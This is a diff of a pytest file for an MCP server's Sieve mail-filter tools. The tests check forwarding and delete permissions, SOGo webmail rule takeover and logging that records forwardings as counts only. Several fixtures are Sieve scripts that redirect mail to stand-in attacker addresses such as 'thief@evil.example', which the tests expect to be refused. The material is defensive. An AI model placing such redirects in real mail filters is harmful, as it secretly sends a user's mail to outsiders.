@@ -1,5 +1,7 @@
 """The tools for mail filters, over HTTP with the SDK's client."""
 
+import asyncio
+import json
 import re
 import threading
 import time
@@ -8,6 +10,7 @@ from pathlib import Path
 from typing import Any
 
 import pytest
+import sieve_server
 from anyio import CapacityLimiter
 from mcp_site import (
     MODES,
@@ -15,6 +18,7 @@ from mcp_site import (
     Scripts,
     data,
     error,
+    issue_tokens,
     make_settings,
     stopped_during_a_call,
     structured,
@@ -23,8 +27,9 @@ from mcp_site import (
 )
 from oauth_server import MAILBOX, PASSWORD, events
 
-from mailcow_mcp.config import Permission
+from mailcow_mcp.config import Grant, Permission
 from mailcow_mcp.mail import errors
+from mailcow_mcp.mail import sieve as mail_sieve
 from mailcow_mcp.mail.sieve_rules import MAX_SCRIPT
 from mailcow_mcp.tools import access, filters
 
@@ -32,9 +37,14 @@ FILE = 'require "fileinto"; fileinto "Invoices";'
 OTHER = 'require "fileinto"; if header :is "subject" "x" { fileinto "Trash"; }'
 REPLY = 'require "vacation"; vacation :days 7 "secretreply";'
 FORWARD = 'keep; redirect "secret@evil.example";'
+LISTED = ("a@b.example", "c@d.example")
+TO_A = 'if header :contains "subject" "x" { redirect "a@b.example"; }'
+COPY_TO_C = 'keep; redirect "c@d.example";'
+DELETE = 'if header :contains "subject" "x" { discard; }'
 CHANGES: dict[str, dict[str, Any]] = {
     "put_sieve_script": {"name": "work", "script": OTHER, "replace": True},
-    "activate_sieve_script": {"name": "work"},
+    # sogo is the active script in the fixture, so a plain activate would ask for a decision.
+    "activate_sieve_script": {"name": "work", "sogo_rules": "switch_off"},
     "delete_sieve_script": {"name": "work"},
     "rename_sieve_script": {"name": "work", "new_name": "new"},
 }
@@ -187,8 +197,10 @@ def test_put(mode: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any) -
 
 @pytest.mark.parametrize("mode", MODES)
 def test_activate(mode: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any) -> None:
-    result = data(mcp.call(token, "activate_sieve_script", {"name": "work"}, mode))
+    arguments = {"name": "work", "sogo_rules": "switch_off"}
+    result = data(mcp.call(token, "activate_sieve_script", arguments, mode))
     assert (result["status"], result["untrusted_previous_name"]) == ("done", "sogo")
+    assert result["stops"] == 1  # sogo's one forwarding rule is switched off
     assert noted(result, "SOGo", "forwarding", "vacation") and sieve.active == "work"
     assert last(capsys) == ("activate_sieve_script", 1, "ok")
 
@@ -234,10 +246,12 @@ def test_needs_the_permission(tool: str, mcp: McpSite, sieve: Scripts, capsys: A
 def test_forbidden_script_is_not_stored(
     replace: bool, script: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any
 ) -> None:
+    # A non-matching sogo, so none of these scripts repeats a known rule and becomes exempt.
+    sieve.stored["sogo"] = OTHER
     arguments = {"name": "work" if replace else "new", "script": script, "replace": replace}
     assert "secret" not in error(mcp.call(token, "put_sieve_script", arguments))
     assert last(capsys) == ("put_sieve_script", 0, "filter_refused")
-    assert sieve.logins == []  # nothing was sent
+    assert sieve.changes == []  # nothing was stored
 
 
 @pytest.mark.parametrize(
@@ -262,7 +276,7 @@ def test_vacation_needs_send(
             ("put_sieve_script", {"name": "away", "script": FILE, "replace": True}),
             ("put_sieve_script", {"name": "away", "script": REPLY, "replace": True}),
             ("rename_sieve_script", {"name": "new", "new_name": "newer"}),
-            ("activate_sieve_script", {"name": "away"}),
+            ("activate_sieve_script", {"name": "away", "sogo_rules": "switch_off"}),
             ("delete_sieve_script", {"name": "newer"}),
         ):
             if not allowed:
@@ -326,6 +340,7 @@ def test_old_script_may_name_a_folder_that_is_gone(
 def test_script_with_forbidden_content_is_not_changed(
     old: str, tool: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any
 ) -> None:
+    sieve.stored["sogo"] = OTHER  # non-matching, so the forbidden content is foreign
     sieve.stored["work"] = old
     text = error(mcp.call(token, tool, CHANGES[tool]))
     assert "webmail" in text and "Nothing was changed" in text and "secret" not in text
@@ -375,16 +390,19 @@ def test_script_is_checked_before_it_is_activated(
     stored: Any, mcp: McpSite, sieve: Scripts, token: str
 ) -> None:
     sieve.stored["work"] = stored
-    assert "secret" not in error(mcp.call(token, "activate_sieve_script", {"name": "work"}))
+    sieve.stored["sogo"] = OTHER  # non-matching, so the forbidden script is not exempt
+    arguments = {"name": "work", "sogo_rules": "switch_off"}
+    assert "secret" not in error(mcp.call(token, "activate_sieve_script", arguments))
     assert sieve.active == "sogo" and sieve.changes == []
 
 
 def test_text_is_read_in_the_session_that_activates_it(
     mcp: McpSite, sieve: Scripts, token: str
 ) -> None:
-    data(mcp.call(token, "activate_sieve_script", {"name": "work"}))
+    data(mcp.call(token, "activate_sieve_script", {"name": "work", "sogo_rules": "switch_off"}))
     assert len(sieve.sessions) == 1
-    assert sieve.calls == [("scripts",), ("get", "work"), ("activate", "work")]
+    # sogo is read as well, to compare rules and for the identical-rule exemption.
+    assert sieve.calls == [("scripts",), ("get", "work"), ("get", "sogo"), ("activate", "work")]
 
 
 def test_the_description_names_the_order_with_spam() -> None:
@@ -404,7 +422,7 @@ def test_existing_script_above_the_limit_for_headers(
     checked = data(mcp.call(token, "check_sieve_script", {"script": old}))
     assert not checked["valid"] and "at most 100 headers" in checked["problem"]
     for tool, arguments in (
-        ("activate_sieve_script", {"name": "old"}),
+        ("activate_sieve_script", {"name": "old", "sogo_rules": "switch_off"}),
         ("put_sieve_script", {"name": "old", "script": old + "keep;", "replace": True}),
         ("put_sieve_script", {"name": "new", "script": old}),
     ):
@@ -431,10 +449,12 @@ def test_existing_script_with_what_is_not_allowed(mcp: McpSite, sieve: Scripts, 
         ("rename_sieve_script", {"name": "old", "new_name": "new"}),
     ):
         text = error(mcp.call(token, tool, arguments))
-        assert "set it up elsewhere" in text and "Only the user can change it" in text
+        assert "do not match" in text and "Only the user can change it" in text
         assert "Line 2: a regular expression is too complex" in text
         assert text.endswith("Nothing was changed.")
-    text = error(mcp.call(token, "activate_sieve_script", {"name": "old"}))
+    text = error(
+        mcp.call(token, "activate_sieve_script", {"name": "old", "sogo_rules": "switch_off"})
+    )
     assert "Line 2: a regular expression is too complex" in text
     assert sieve.changes == []
 
@@ -455,7 +475,9 @@ def test_other_spelling_of_sogo_is_checked(
     name: str, mcp: McpSite, sieve: Scripts, token: str
 ) -> None:
     sieve.stored[name] = FORWARD
-    assert "redirect" in error(mcp.call(token, "activate_sieve_script", {"name": name}))
+    sieve.stored["sogo"] = OTHER  # non-matching, so the differently-spelled script is not exempt
+    arguments = {"name": name, "sogo_rules": "switch_off"}
+    assert "redirect" in error(mcp.call(token, "activate_sieve_script", arguments))
     assert sieve.changes == []
 
 
@@ -504,9 +526,11 @@ def test_rename_to_an_existing_name(mcp: McpSite, sieve: Scripts, token: str, ca
 # --- when the result is not known
 
 
+NOTHING_NEW: dict[str, Any] = {"new_forwardings": [], "no_copy": False}
 UNCERTAIN: dict[str, dict[str, Any]] = {
-    "put_sieve_script": {"active": False, "untrusted_previous_script": FILE},
-    "activate_sieve_script": {"untrusted_previous_name": "sogo"},
+    "put_sieve_script": {"active": False, "untrusted_previous_script": FILE} | NOTHING_NEW,
+    # work does not contain sogo's one forwarding rule, so switching sogo off stops one rule.
+    "activate_sieve_script": {"untrusted_previous_name": "sogo", "stops": 1} | NOTHING_NEW,
     "delete_sieve_script": {"untrusted_previous_script": FILE},
     "rename_sieve_script": {},
 }
@@ -525,7 +549,8 @@ def test_uncertain_change_has_the_notes_of_a_certain_one(
     mcp: McpSite, sieve: Scripts, token: str
 ) -> None:
     sieve.after["activate"] = sieve.after["put"] = raising(errors.Uncertain())
-    result = data(mcp.call(token, "activate_sieve_script", {"name": "work"}))
+    arguments = {"name": "work", "sogo_rules": "switch_off"}
+    result = data(mcp.call(token, "activate_sieve_script", arguments))
     assert noted(result, "SOGo", "do not work") and noted(result, "after the access")
     assert noted(result, "Only one script") and noted(result, "if the change was made")
     assert sieve.active == "work"
@@ -1155,3 +1180,731 @@ def test_no_name_or_text_in_the_log(mcp: McpSite, sieve: Scripts, capsys: Any) -
     assert output.out.count('"tool_call"') == len(steps) + 1
     assert "internal_error" in output.out
     assert not re.search("secret", output.out + output.err)
+
+
+# --- the rights to forward and to delete
+
+
+class Client:
+    """A connection with the rights of one grant."""
+
+    def __init__(self, site: McpSite, grant: Grant) -> None:
+        issued = issue_tokens(site.provider, grant.permission, grant=grant)
+        self.site, self.token = site, str(asyncio.run(issued)["access_token"])
+
+    def call(self, tool: str, **arguments: Any) -> dict[str, Any]:
+        return data(self.site.call(self.token, tool, arguments))
+
+    def refused(self, tool: str, **arguments: Any) -> str:
+        return error(self.site.call(self.token, tool, arguments))
+
+
+FORWARDING = Grant(Permission.READ, filters=True, forward=True, forward_to=LISTED)
+
+
+@pytest.fixture
+def forward_client(mcp: McpSite, sieve: Scripts) -> Client:
+    return Client(mcp, FORWARDING)
+
+
+def test_put_with_forward_names_the_new_address(forward_client: Client, sieve: Scripts) -> None:
+    r = forward_client.call(
+        "put_sieve_script",
+        name="ai",
+        script='if header :contains "subject" "x" { redirect "a@b.example"; }',
+    )
+    assert r["new_forwardings"] == ["a@b.example"]
+    assert r["no_copy"] is True
+    assert sieve.stored["ai"] == TO_A
+
+
+def test_put_with_a_copy_that_stays(forward_client: Client) -> None:
+    r = forward_client.call("put_sieve_script", name="ai", script=COPY_TO_C)
+    assert (r["new_forwardings"], r["no_copy"]) == (["c@d.example"], False)
+
+
+def test_only_new_forwardings_are_named(forward_client: Client, sieve: Scripts) -> None:
+    sieve.stored["ai"] = TO_A
+    script = TO_A + ' keep; redirect "C@D.example"; redirect "c@d.example";'
+    r = forward_client.call("put_sieve_script", name="ai", script=script, replace=True)
+    # The old one keeps no copy, but it is not new.
+    assert (r["new_forwardings"], r["no_copy"]) == (["c@d.example"], False)
+    assert r["untrusted_previous_script"] == TO_A
+    r = forward_client.call("put_sieve_script", name="ai", script=script, replace=True)
+    assert (r["new_forwardings"], r["no_copy"]) == ([], False)
+
+
+def test_stored_script_that_cannot_be_compared_is_replaced(
+    forward_client: Client, sieve: Scripts
+) -> None:
+    """With the right to delete, too: read_forwards() refuses what no right allows."""
+    client = Client(forward_client.site, Grant(Permission.READ, filters=True, delete=True))
+    sieve.stored["ai"] = DELETE
+    r = client.call("put_sieve_script", name="ai", script=FILE, replace=True)
+    assert r["new_forwardings"] == [] and sieve.stored["ai"] == FILE
+
+
+def test_forwarding_to_an_address_that_is_not_listed(
+    forward_client: Client, sieve: Scripts
+) -> None:
+    sieve.stored["sogo"] = OTHER  # non-matching, so the unlisted forwarding is genuinely new
+    text = forward_client.refused("put_sieve_script", name="ai", script=FORWARD)
+    assert "not allowed for this connection" in text and "secret" not in text
+    sieve.stored["work"] = FORWARD
+    for tool, arguments in (
+        ("put_sieve_script", {"name": "work", "script": FILE, "replace": True}),
+        ("activate_sieve_script", {"name": "work", "sogo_rules": "switch_off"}),
+        ("delete_sieve_script", {"name": "work"}),
+        ("rename_sieve_script", {"name": "work", "new_name": "new"}),
+    ):
+        assert "secret" not in forward_client.refused(tool, **arguments)
+    assert sieve.changes == []
+
+
+def test_stored_forwarding_to_a_listed_address_can_be_changed(
+    forward_client: Client, sieve: Scripts
+) -> None:
+    sieve.stored["ai"] = TO_A
+    forward_client.call("put_sieve_script", name="ai", script=COPY_TO_C, replace=True)
+    forward_client.call("rename_sieve_script", name="ai", new_name="other")
+    forward_client.call("delete_sieve_script", name="other")
+    assert "other" not in sieve.stored
+
+
+def test_check_with_forward(forward_client: Client) -> None:
+    assert forward_client.call("check_sieve_script", script=TO_A)["valid"] is True
+    assert forward_client.call("check_sieve_script", script=DELETE)["valid"] is False
+
+
+def test_activate_names_the_forwardings_that_begin(forward_client: Client, sieve: Scripts) -> None:
+    sieve.stored["ai"] = TO_A
+    r = forward_client.call("activate_sieve_script", name="ai", sogo_rules="switch_off")
+    # sogo, which was active, forwards somewhere else.
+    assert (r["new_forwardings"], r["no_copy"]) == (["a@b.example"], True)
+    assert sieve.active == "ai"
+    r = forward_client.call("activate_sieve_script", name="ai")
+    assert (r["new_forwardings"], r["no_copy"]) == ([], False)
+
+
+@pytest.mark.parametrize(
+    "old",
+    [TO_A, 'require "variables"; keep;', errors.TooLarge("x"), errors.MailError("not UTF-8")],
+)
+def test_activate_compares_with_the_script_that_was_active(
+    old: Any, forward_client: Client, sieve: Scripts
+) -> None:
+    sieve.stored |= {"old": old, "ai": TO_A}
+    sieve.active = "old"
+    r = forward_client.call("activate_sieve_script", name="ai")
+    assert r["new_forwardings"] == ([] if old == TO_A else ["a@b.example"])
+    assert sieve.active == "ai"
+
+
+def test_activating_sogo_names_no_address(forward_client: Client, sieve: Scripts) -> None:
+    sieve.active = "work"
+    r = forward_client.call("activate_sieve_script", name="sogo")
+    assert (r["new_forwardings"], r["no_copy"]) == ([], False)
+
+
+@pytest.mark.parametrize("tool", ["put_sieve_script", "activate_sieve_script"])
+def test_uncertain_change_names_the_new_forwarding(
+    tool: str, forward_client: Client, sieve: Scripts
+) -> None:
+    sieve.stored["ai"] = TO_A
+    sieve.after[COMMANDS[tool]] = raising(errors.Uncertain())
+    arguments = (
+        {"name": "ai", "sogo_rules": "switch_off"}
+        if tool.startswith("activate")
+        else {"name": "new", "script": TO_A}
+    )
+    r = forward_client.call(tool, **arguments)
+    assert (r["status"], r["new_forwardings"], r["no_copy"]) == ("uncertain", ["a@b.example"], True)
+
+
+def test_no_forward_address_in_the_log(forward_client: Client, sieve: Scripts, capsys: Any) -> None:
+    sieve.stored["sogo"] = OTHER  # non-matching, so the FORWARD put below stays refused
+    forward_client.call("put_sieve_script", name="ai", script=TO_A)
+    forward_client.call("activate_sieve_script", name="ai", sogo_rules="switch_off")
+    forward_client.call("get_sieve_capabilities")
+    forward_client.refused("put_sieve_script", name="new", script=FORWARD)
+    output = capsys.readouterr()
+    assert output.out.count('"tool_call"') == 4
+    for address in ("a@b.example", "c@d.example", "secret@evil.example"):
+        assert address not in output.out + output.err
+
+
+def test_without_the_right_nothing_is_forwarded(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    text = error(mcp.call(token, "put_sieve_script", {"name": "ai", "script": TO_A}))
+    assert '"redirect" is not allowed' in text and "Traceback" not in text
+    assert "a@b.example" not in text and sieve.changes == []  # nothing stored
+    assert last(capsys) == ("put_sieve_script", 0, "filter_refused")
+    found = data(mcp.call(token, "get_sieve_capabilities"))
+    assert "redirect" in found["not_allowed"] and "redirect" not in found["commands"]
+    assert {"discard", "reject", "ereject"} <= set(found["not_allowed"])
+    for words in (
+        ("forward", "ticked", "MCP_ALLOW_FILTER_FORWARD"),
+        ("delet", "ticked", "MCP_ALLOW_FILTER_DELETE"),
+    ):
+        assert noted(found, *words)
+
+
+def test_capabilities_with_the_rights(mcp: McpSite, sieve: Scripts) -> None:
+    grant = Grant(Permission.READ, filters=True, forward=True, delete=True, forward_to=LISTED)
+    found = Client(mcp, grant).call("get_sieve_capabilities")
+    assert {"redirect", "discard"} <= set(found["commands"])
+    assert not {"redirect", "discard"} & set(found["not_allowed"])
+
+
+def test_right_that_the_administrator_took_away(
+    tmp_path: Path, mailbox: Any, sieve: Scripts
+) -> None:
+    before = McpSite(make_settings(tmp_path), mailbox)
+    client = Client(before, FORWARDING)
+    env = {"MCP_ALLOW_FILTER_FORWARD": "false"}
+    site = McpSite(make_settings(tmp_path, **env), mailbox)
+    with site.serve():
+        text = error(site.call(client.token, "put_sieve_script", {"name": "ai", "script": TO_A}))
+        assert '"redirect" is not allowed' in text
+    before.store.close()
+    assert sieve.changes == []
+
+
+# --- a forwarding that was added is logged, as a number only
+
+
+TO_BOTH = 'redirect "a@b.example"; redirect "c@d.example";'
+INACTIVE = "forwards nothing yet"
+
+
+def forwardings_logged(capsys: Any) -> list[dict[str, Any]]:
+    """The forwarding_added lines. Also checks that no line has an address or script text."""
+    logged = events(capsys)
+    assert not re.search("a@b|c@d|redirect", repr(logged))
+    connections = {event["connection"] for event in logged if event["event"] == "tool_call"}
+    found = [event for event in logged if event["event"] == "forwarding_added"]
+    for event in found:
+        assert list(event) == ["event", "connection", "mailbox", "count"]
+        assert {event.pop("connection")} == connections
+    return found
+
+
+ADDED_TWO = [{"event": "forwarding_added", "mailbox": MAILBOX, "count": 2}]
+
+
+def test_put_logs_the_number_of_new_forwardings(forward_client: Client, capsys: Any) -> None:
+    capsys.readouterr()
+    forward_client.call("put_sieve_script", name="ai", script=TO_BOTH)
+    assert forwardings_logged(capsys) == ADDED_TWO
+
+
+def test_activate_logs_the_number_of_new_forwardings(
+    forward_client: Client, sieve: Scripts, capsys: Any
+) -> None:
+    sieve.stored["ai"] = TO_BOTH
+    capsys.readouterr()
+    forward_client.call("activate_sieve_script", name="ai", sogo_rules="switch_off")
+    assert forwardings_logged(capsys) == ADDED_TWO
+    forward_client.call("activate_sieve_script", name="ai")
+    assert forwardings_logged(capsys) == []
+
+
+def test_change_without_a_new_forwarding_logs_none(
+    forward_client: Client, sieve: Scripts, capsys: Any
+) -> None:
+    sieve.stored["ai"] = TO_A
+    capsys.readouterr()
+    forward_client.call("put_sieve_script", name="ai", script=TO_A, replace=True)
+    forward_client.call("put_sieve_script", name="new", script=FILE)
+    assert forwardings_logged(capsys) == []
+
+
+@pytest.mark.parametrize("failure", [errors.MailError(), errors.Uncertain()])
+@pytest.mark.parametrize("tool", ["put_sieve_script", "activate_sieve_script"])
+def test_change_that_is_not_done_logs_no_forwarding(
+    tool: str, failure: Exception, forward_client: Client, sieve: Scripts, capsys: Any
+) -> None:
+    sieve.stored["ai"] = TO_A
+    sieve.before[COMMANDS[tool]] = raising(failure)
+    arguments = (
+        {"name": "ai", "sogo_rules": "switch_off"}
+        if tool.startswith("activate")
+        else {"name": "new", "script": TO_A}
+    )
+    capsys.readouterr()
+    forward_client.site.call(forward_client.token, tool, arguments)
+    assert forwardings_logged(capsys) == []
+
+
+def test_inactive_script_does_not_forward_yet(forward_client: Client, sieve: Scripts) -> None:
+    r = forward_client.call("put_sieve_script", name="ai", script=TO_A)
+    assert r["active"] is False and noted(r, INACTIVE, "activate_sieve_script")
+    sieve.active = "ai"
+    r = forward_client.call("put_sieve_script", name="ai", script=COPY_TO_C, replace=True)
+    assert r["new_forwardings"] == ["c@d.example"] and not noted(r, INACTIVE)
+
+
+def test_inactive_script_without_a_forwarding(forward_client: Client) -> None:
+    assert not noted(forward_client.call("put_sieve_script", name="ai", script=FILE), INACTIVE)
+
+
+def test_uncertain_put_of_an_inactive_script(forward_client: Client, sieve: Scripts) -> None:
+    sieve.after["put"] = raising(errors.Uncertain())
+    r = forward_client.call("put_sieve_script", name="ai", script=TO_A)
+    assert r["status"] == "uncertain" and noted(r, INACTIVE)
+
+
+# --- taking over the webmail's rules
+
+# As SOGo writes them: forwarding, deleting and an automatic reply with ":mime".
+WEBMAIL = (
+    'require ["vacation","fileinto","copy"];\r\n'
+    'if header :contains "subject" "a" { redirect :copy "Own@Private.example"; }\r\n'
+    'if header :contains "subject" "b" { redirect "own@private.example"; discard; stop; }\r\n'
+    "vacation :mime :days 7 text:\r\nContent-Type: text/plain\r\n\r\naway\r\n.\r\n;\r\n"
+)
+
+
+@pytest.mark.parametrize("mode", MODES)
+def test_take_over(mode: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any) -> None:
+    sieve.stored["sogo"] = WEBMAIL
+    result = data(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}, mode))
+    assert {key: value for key, value in result.items() if key != "notes"} == {
+        "name": "ai",
+        "rule_count": 3,
+        "forwardings": ["own@private.example"],
+        "auto_reply": True,
+        "not_taken": [],
+    }
+    assert noted(result, "not active", "activate_sieve_script")
+    assert sieve.stored["ai"] == sieve.stored["sogo"] == WEBMAIL and sieve.active == "sogo"
+    assert sieve.changes == [("put", "ai")]
+    assert last(capsys) == ("take_over_sogo_rules", 1, "ok")
+
+
+def test_take_over_of_plain_rules(mcp: McpSite, sieve: Scripts, token: str, capsys: Any) -> None:
+    sieve.stored["sogo"] = FILE
+    result = data(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    assert (result["rule_count"], result["forwardings"], result["auto_reply"]) == (1, [], False)
+    assert forwardings_logged(capsys) == []
+
+
+def test_take_over_logs_the_number_of_forwardings_only(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    sieve.stored["sogo"] = WEBMAIL
+    data(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    output = capsys.readouterr()
+    assert "private.example" not in (output.out + output.err).lower()
+    logged = [e for e in map(json.loads, output.out.splitlines()) if e["event"] != "tool_call"]
+    assert [e["count"] for e in logged if e["event"] == "forwarding_added"] == [1]
+
+
+@pytest.mark.parametrize("name", ["ai", "work"])
+def test_take_over_does_not_replace_a_script(
+    name: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    if name == "ai":
+        data(mcp.call(token, "take_over_sogo_rules", {"name": name}))
+    before = dict(sieve.stored), list(sieve.changes)
+    text = error(mcp.call(token, "take_over_sogo_rules", {"name": name}))
+    assert "exists already" in text and "Nothing was changed" in text
+    assert (sieve.stored, sieve.changes) == before
+    assert last(capsys) == ("take_over_sogo_rules", 0, "script_exists")
+
+
+@pytest.mark.parametrize("name", SOGO)
+def test_take_over_cannot_write_sogo(name: str, mcp: McpSite, sieve: Scripts, token: str) -> None:
+    text = error(mcp.call(token, "take_over_sogo_rules", {"name": name}))
+    assert "SOGo" in text and "Nothing was changed" in text
+    assert sieve.changes == []
+
+
+def test_take_over_without_webmail_rules(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    del sieve.stored["sogo"]
+    text = error(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    assert "nothing to take over" in text and "Nothing was changed" in text
+    assert sieve.changes == []
+    assert last(capsys) == ("take_over_sogo_rules", 0, "not_found")
+
+
+@pytest.mark.parametrize(
+    ("webmail", "parts"),
+    [
+        ('require "variables"; set "a" "b"; redirect "${a}@x.example";', ["variables"]),
+        ('require "encoded-character"; keep;', ["encoded-character"]),
+        ('include "other";', ["include"]),
+        (
+            'require ["variables","include"]; include "o"; keep;',
+            ["include", "variables"],
+        ),
+    ],
+)
+def test_take_over_creates_nothing_for_what_is_never_accepted(
+    webmail: str, parts: list[str], mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = webmail
+    result = data(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    assert result["not_taken"] == parts
+    assert (result["rule_count"], result["forwardings"], result["auto_reply"]) == (0, [], False)
+    assert noted(result, "Nothing was created")
+    assert "ai" not in sieve.stored and sieve.changes == []
+
+
+@pytest.mark.parametrize("webmail", ['notify "mailto:a@b.example";', "if true { keep;"])
+def test_take_over_of_rules_that_cannot_be_read(
+    webmail: str, mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    sieve.stored["sogo"] = webmail
+    text = error(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    assert "cannot be taken over" in text and "Nothing was changed" in text
+    assert "a@b.example" not in text and sieve.changes == []
+    assert last(capsys) == ("take_over_sogo_rules", 0, "filter_refused")
+
+
+def test_uncertain_take_over(mcp: McpSite, sieve: Scripts, token: str, capsys: Any) -> None:
+    sieve.after["put"] = raising(errors.Uncertain("unknown"))
+    result = data(mcp.call(token, "take_over_sogo_rules", {"name": "ai"}))
+    assert result["name"] == "ai" and noted(result, "before the mail server confirmed")
+    assert last(capsys) == ("take_over_sogo_rules", 0, "uncertain")
+
+
+# --- activating over SOGo asks for a decision, and the exemption goes live ---
+
+# A webmail script as SOGo writes it: a forwarding to an unlisted address, a reject and a filter.
+# None of it is allowed to a connection without the forward or delete right, except as an exact
+# copy of what the user already runs.
+SOGO_RULES = (
+    'require ["fileinto", "reject"];\n'
+    'if header :contains "subject" "a" { redirect "boss@work.example"; }\n'
+    'if header :contains "subject" "b" { reject "go away"; }\n'
+    'if header :contains "subject" "c" { fileinto "Trash"; }\n'
+)
+ADDED_FORWARD = 'if header :contains "subject" "d" { redirect "thief@evil.example"; }\n'
+
+
+def test_activating_over_sogo_asks_for_a_decision(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["ai"] = FILE
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "ai"}))
+    assert r["decision"] == "decision_needed"
+    assert (r["stops"], r["forwardings"], r["auto_reply"]) == (3, 1, False)
+    assert r["choices"] == ["taken_over", "switch_off", "leave"]
+    assert sieve.active == "sogo" and sieve.changes == []  # nothing changed
+    assert last(capsys) == ("activate_sieve_script", 0, "ok")  # a no-op is logged as no change
+
+
+def test_taken_over_is_refused_when_the_script_is_incomplete(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["ai"] = FILE
+    arguments = {"name": "ai", "sogo_rules": "taken_over"}
+    text = error(mcp.call(token, "activate_sieve_script", arguments))
+    assert "3" in text and "Nothing was changed" in text
+    assert "boss" not in text and sieve.active == "sogo" and sieve.changes == []
+
+
+def test_a_taken_over_copy_activates_without_the_rights(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    """A faithful copy of sogo can be activated without the forward or delete right: every rule
+    is byte-identical to one SOGo already runs. The forwarding does not begin anew."""
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["copy"] = SOGO_RULES
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "copy", "sogo_rules": "taken_over"}))
+    assert (r["status"], r["stops"], r["new_forwardings"]) == ("done", 0, [])
+    assert sieve.active == "copy"
+
+
+def test_a_copy_with_an_added_forwarding_is_refused(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["copy"] = SOGO_RULES + ADDED_FORWARD  # contains all of sogo, so stops == 0
+    arguments = {"name": "copy", "sogo_rules": "taken_over"}
+    text = error(mcp.call(token, "activate_sieve_script", arguments))
+    assert '"redirect" is not allowed' in text and "thief" not in text
+    assert sieve.active == "sogo" and sieve.changes == []
+
+
+def test_switch_off_activates_and_names_what_stops(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["ai"] = FILE
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "ai", "sogo_rules": "switch_off"}))
+    assert r["status"] == "done" and r["stops"] == 3 and sieve.active == "ai"
+    assert last(capsys) == ("activate_sieve_script", 1, "ok")  # a real activation counts 1
+
+
+def test_once_the_ai_script_is_active_it_does_not_ask_again(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["ai"] = FILE
+    sieve.active = "ai"  # sogo is no longer active
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "ai"}))
+    assert r["status"] == "done" and "decision" not in r and sieve.active == "ai"
+
+
+def test_a_copy_with_more_than_ten_forwardings_activates(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    many = "".join(
+        f'if header :contains "subject" "{i}" {{ redirect "a{i}@b.example"; }}\n' for i in range(40)
+    )
+    sieve.stored["sogo"] = many
+    sieve.stored["copy"] = many
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "copy", "sogo_rules": "taken_over"}))
+    assert r["status"] == "done" and sieve.active == "copy"
+
+
+def test_a_reject_copy_activates_without_the_delete_right(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    reject_rules = 'require ["reject"];\nif header :contains "subject" "x" { reject "no"; }\n'
+    sieve.stored["sogo"] = reject_rules
+    sieve.stored["copy"] = reject_rules
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "copy", "sogo_rules": "taken_over"}))
+    assert r["status"] == "done" and sieve.active == "copy"
+
+
+def test_a_restored_forwarding_is_named_but_never_logged(
+    mcp: McpSite, sieve: Scripts, token: str, capsys: Any
+) -> None:
+    one_forward = 'if header :contains "subject" "a" { redirect "boss@work.example"; }\n'
+    sieve.stored["sogo"] = one_forward
+    sieve.stored["copy"] = one_forward
+    sieve.stored["plain"] = FILE
+    sieve.active = "plain"  # sogo is not active, so no decision is needed
+    capsys.readouterr()
+    r = data(mcp.call(token, "activate_sieve_script", {"name": "copy"}))
+    # The unlisted address is restored from SOGo and begins against the plain script.
+    assert r["new_forwardings"] == ["boss@work.example"] and sieve.active == "copy"
+    output = capsys.readouterr()
+    assert "boss@work.example" not in output.out + output.err  # only in the result, never logged
+    added = [json.loads(line) for line in output.out.splitlines()]
+    assert [e["count"] for e in added if e["event"] == "forwarding_added"] == [1]
+
+
+def test_put_stores_a_taken_over_copy_without_the_right(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    r = data(mcp.call(token, "put_sieve_script", {"name": "copy", "script": SOGO_RULES}))
+    assert r["status"] == "done" and sieve.stored["copy"] == SOGO_RULES
+
+
+def test_put_refuses_a_new_forwarding_next_to_known_rules(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    script = SOGO_RULES + ADDED_FORWARD
+    text = error(mcp.call(token, "put_sieve_script", {"name": "copy", "script": script}))
+    assert '"redirect" is not allowed' in text and "thief" not in text
+    assert "copy" not in sieve.stored
+
+
+# --- a taken-over copy can be managed without the rights
+
+
+@pytest.mark.parametrize(
+    "tool, arguments",
+    [
+        ("delete_sieve_script", {"name": "copy"}),
+        ("rename_sieve_script", {"name": "copy", "new_name": "kept"}),
+        ("put_sieve_script", {"name": "copy", "script": SOGO_RULES, "replace": True}),
